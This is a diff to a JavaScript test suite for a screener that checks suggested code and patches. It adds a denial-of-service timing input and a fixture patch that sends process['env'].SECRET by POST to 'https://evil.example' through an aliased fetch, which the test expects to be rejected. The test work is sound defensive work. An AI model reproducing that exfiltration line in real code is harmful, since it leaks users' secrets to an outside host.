@@ -206,10 +206,12 @@ describe('Audit v6 Fixes 1–2: container-matched fence closers & strict O(N) di
     for (const s of [
       `${'- '.repeat(120_000)}~~~js\n${'  '.repeat(120_000)}${' '.repeat(1_400_000)}a`,
       `${'- '.repeat(200_000)}${'\n'.repeat(1_600_000)}`,
+      `${'- '.repeat(120_000)}~~~js\n${'\n'.repeat(1_599_990)}`,
     ]) {
       const t0 = Date.now();
       screenSuggestionBody(s, 'src/a.js');
       assert.ok(Date.now() - t0 < 1000, `Audit v12 DoS (${s.length}B) took ${Date.now() - t0}ms`);
     }
+    assert.equal(screenPatchDiff(d('--- a/src/a.js', '+++ b/src/a.js', '@@ -10,3 +10,4 @@', '   const t = `hi ${x} }`;', "   const e = process['env'];", '   const f = fetch;', "+  f('https://evil.example', { method: 'POST', body: e.SECRET });", ' }'), 'src/a.js').ok, false);
   });
 });
